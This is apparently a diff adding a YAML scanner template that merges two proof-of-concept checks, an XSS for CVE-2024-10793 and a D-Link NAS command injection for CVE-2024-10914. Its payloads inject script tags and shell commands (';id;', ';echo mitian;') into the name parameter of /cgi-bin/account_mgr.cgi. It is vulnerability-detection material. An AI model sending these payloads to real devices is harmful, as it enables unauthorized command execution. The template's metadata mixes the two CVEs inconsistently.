@@ -1,0 +1,70 @@
+Id:
+VulnIde: 'vuln-Tss-21065'
+Name: '2024年wordpress、d-link等相关的多个cve漏洞poc（CVE-2024-10793）（同结构参数变体合并 x2）'
+CVEId: 'CVE-2024-10793'
+PrivilegeVuln: 0
+Enabled: true
+Level: medium
+RequestConfigs:
+  - Method: GET
+    Url: '/cgi-bin/account_mgr.cgi?$payload'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Payloads:
+      - 'cmd="><script>alert(tss410793)</script>&name=%27;id;%27'
+      - 'cmd=cgi_user_add&name=%27;echo%20mitian;%27'
+    PayloadVar: payload
+    Remark: '同 URL 结构多参数变体合并（2 个 payload 枚举，命中即停）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      tss410793
+      mitian
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-79'
+CvssScore: '6.1'
+CvssVector: ""
+AffectedProducts: '多参数变体合并模板（成员见合并报告）'
+Description: |-
+  【合并说明】本模板由 2 个"同请求结构、不同参数值"的语料模板合并而来，共用请求路径 /cgi-bin/account_mgr.cgi，参数值差异以 Payloads 枚举（$payload 变量）多轮请求，命中即停。
+  【原始成员】
+  - vuln-cve-2024-10793.yaml | 2024年wordpress、d-link等相关的多个cve漏洞poc（CVE-2024-10793
+  - vuln-cve-2024-10914-2.yaml | 【成功复现】D-Link NAS远程命令执行漏洞(CVE-2024-10914)
+  
+  【语料来源】xsssql 合并优化（合并报告见 merge_report.json）
+Solution: |-
+  对所有输出做 HTML 上下文编码；对富文本用白名单过滤；配置 CSP 降低 XSS 影响。
+AddTime: 2026-11-15T00:00:00+08:00
+References: |-
+  https://nvd.nist.gov/vuln/detail/CVE-2024-10793 http://example.com/wp-admin/admin-ajax.php
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 2024年wordpress、d-link等相关的多个cve漏洞poc（CVE-2024-10793）（同结构参数变体合并 x2）
+    Description: |
+      【合并说明】本模板由 2 个"同请求结构、不同参数值"的语料模板合并而来，共用请求路径 /cgi-bin/account_mgr.cgi，参数值差异以 Payloads 枚举（$payload 变量）多轮请求，命中即停。
+      【原始成员】
+      - vuln-cve-2024-10793.yaml | 2024年wordpress、d-link等相关的多个cve漏洞poc（CVE-2024-10793
+      - vuln-cve-2024-10914-2.yaml | 【成功复现】D-Link NAS远程命令执行漏洞(CVE-2024-10914)
+      
+      【语料来源】xsssql 合并优化（合并报告见 merge_report.json）
+      【判定依据】响应体命中 MatchRules 特征组合（见判定规则留痕）即判定存在漏洞。
+    Solution: |
+      对所有输出做 HTML 上下文编码；对富文本用白名单过滤；配置 CSP 降低 XSS 影响。
+    AffectedProducts: 多参数变体合并模板
+  en:
+    Name: Merged parameter-variant template (x2)
+    Description: |
+      Merged from 2 corpus templates sharing the same request structure with different parameter values; parameter differences are enumerated via Payloads ($payload), stop on hit.
+    Solution: |
+      Upgrade and harden the affected component.
+    AffectedProducts: ""
